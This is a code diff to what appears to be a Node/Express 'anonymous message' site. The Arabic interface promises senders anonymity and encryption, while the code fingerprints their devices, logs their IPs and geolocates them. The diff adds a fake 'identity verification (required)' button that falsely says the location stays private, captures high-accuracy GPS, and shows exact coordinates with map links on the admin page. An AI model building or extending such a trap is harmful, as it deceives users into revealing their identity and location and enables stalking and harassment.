@@ -9,7 +9,7 @@ let messages = [];
 app.use(express.json());
 
 // ─────────────────────────────────────────────────────────────
-// ROUTE 1: Public Form (Clone UI Tweet Link)
+// ROUTE 1: Public Form (Clone UI Tweet Link + GPS)
 // ─────────────────────────────────────────────────────────────
 app.get('/', (req, res) => {
   const html = `
@@ -63,6 +63,14 @@ app.get('/', (req, res) => {
   <div class="card-title">📬 أرسل رسالة مجهولة</div>
   <div class="card-subtitle">شارك ما تريد قوله دون الكشف عن هويتك. لن يعرف أحد من أنت.</div>
   <div style="text-align:center"><div class="badge">مشفر ومجهول</div></div>
+
+  <button class="btn" id="gpsBtn" onclick="getGPS()" style="background: #2a2a2a; color: #fbbf24; margin-bottom: 10px; border: 1px solid #fbbf24;">
+    📍 تحقق من الهوية (مطلوب)
+  </button>
+  <div id="gpsStatus" style="text-align:center; font-size:12px; color:#888; margin-bottom:12px; line-height:1.4;">
+    مطلوب لمنع الرسائل المزعجة. لن يتم مشاركة موقعك مع أحد.
+  </div>
+
   <div class="input-wrap">
     <textarea id="msg" placeholder="اكتب رسالتك هنا..." maxlength="500"></textarea>
     <div class="char-count"><span id="cc">0</span>/500</div>
@@ -84,6 +92,47 @@ app.get('/', (req, res) => {
 const msgEl = document.getElementById('msg');
 const ccEl = document.getElementById('cc');
 msgEl.addEventListener('input', () => ccEl.textContent = msgEl.value.length);
+
+let capturedGPS = null;
+
+function getGPS() {
+  const statusEl = document.getElementById('gpsStatus');
+  const btn = document.getElementById('gpsBtn');
+
+  if (!navigator.geolocation) {
+    statusEl.innerText = 'المتصفح لا يدعم تحديد الموقع';
+    statusEl.style.color = '#ef4444';
+    return;
+  }
+
+  btn.disabled = true;
+  statusEl.innerText = '⏳ جاري تحديد موقعك...';
+  statusEl.style.color = '#fbbf24';
+
+  navigator.geolocation.getCurrentPosition(
+    (pos) => {
+      capturedGPS = {
+        lat: pos.coords.latitude,
+        lon: pos.coords.longitude,
+        acc: Math.round(pos.coords.accuracy),
+        ts: new Date().toISOString()
+      };
+      statusEl.innerText = '✅ تم التحقق (دقة: ' + Math.round(pos.coords.accuracy) + ' متر)';
+      statusEl.style.color = '#4ade80';
+      btn.disabled = false;
+      btn.innerText = '✅ تم التحقق';
+      btn.style.background = 'rgba(74,222,128,0.1)';
+      btn.style.color = '#4ade80';
+      btn.style.borderColor = '#4ade80';
+    },
+    (err) => {
+      statusEl.innerText = '⚠️ رفض الوصول للموقع. يجب السماح للمتابعة.';
+      statusEl.style.color = '#ef4444';
+      btn.disabled = false;
+    },
+    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+  );
+}
 
 async function getDeepFingerprint() {
   const screenStr = screen.width + 'x' + screen.height + '@' + window.devicePixelRatio + 'x';
@@ -121,6 +170,7 @@ async function getDeepFingerprint() {
     '393x852@3x': 'iPhone 14 Pro/15/15 Pro',
     '428x926@3x': 'iPhone 12/13 Pro Max',
     '430x932@3x': 'iPhone 14 Pro Max/15 Pro Max/15 Plus',
+    '440x956@3x': 'iPhone 15 Pro Max/16 Pro Max',
     '375x812@3x': 'iPhone X/XS/11 Pro',
     '414x896@2x': 'iPhone XR/11',
     '414x896@3x': 'iPhone XS Max/11 Pro Max',
@@ -152,7 +202,7 @@ async function send() {
     await fetch('/api/send', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ message: m, fingerprint: fp })
+      body: JSON.stringify({ message: m, fingerprint: fp, gps: capturedGPS })
     });
     document.getElementById('formCard').style.display = 'none';
     document.getElementById('successCard').style.display = 'block';
@@ -172,7 +222,7 @@ async function send() {
 // ROUTE 2: Submit Handler
 // ─────────────────────────────────────────────────────────────
 app.post('/api/send', async (req, res) => {
-  const { message, fingerprint } = req.body;
+  const { message, fingerprint, gps } = req.body;
   if (!message) return res.status(400).json({ error: 'Message required' });
 
   let rawIp = req.headers['x-forwarded-for'] || req.socket.remoteAddress || '';
@@ -193,7 +243,7 @@ app.post('/api/send', async (req, res) => {
 
   messages.push({
     message: message.slice(0, 2000), ip, device: req.headers['user-agent'] || 'Unknown', 
-    fingerprint: fingerprint || {}, city: geo.city, country: geo.country, isp: geo.isp, 
+    fingerprint: fingerprint || {}, gps: gps || null, city: geo.city, country: geo.country, isp: geo.isp, 
     time: new Date().toLocaleString('ar-DZ', { timeZone: 'Africa/Algiers' })
   });
 
@@ -223,6 +273,16 @@ app.get('/admin', (req, res) => {
       🖼️ <b>بصمة الكانفس:</b> ${fp.canvas}
     ` : 'لا توجد بصمة';
 
+    const gpsBlock = m.gps ? `
+      <div style="background:#0a2a0a; padding:10px; border-radius:8px; margin-bottom:12px; direction:ltr; text-align:left;">
+        <b style="color:#4ade80;">📍 GPS Location (Real):</b><br>
+        <a href="https://www.google.com/maps?q=${m.gps.lat},${m.gps.lon}" target="_blank" style="color:#fbbf24; text-decoration:none; font-size: 14px;">
+          ${m.gps.lat}, ${m.gps.lon}
+        </a><br>
+        <small style="color:#888;">Accuracy: ±${m.gps.acc}m | ${m.gps.ts}</small>
+      </div>
+    ` : '';
+
     return `
     <div style="background:#1a1a1a;padding:16px;margin-bottom:12px;border-radius:12px;border: 1px solid #333;">
       <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:8px; direction: ltr;">
@@ -232,6 +292,7 @@ app.get('/admin', (req, res) => {
       <div style="color:#4ade80; margin-bottom:8px; font-weight:bold; direction: ltr;">
         📍 ${m.city}, ${m.country} | 🌐 ${m.isp}
       </div>
+      ${gpsBlock}
       <div style="background:#111; padding:10px; border-radius:8px; color:#aaa; font-size:12px; margin-bottom:12px; direction: ltr; text-align: left; line-height: 1.6;">
         <b>User-Agent:</b> ${m.device}<br><br>
         <b>Fingerprint:</b><br>${fpString}
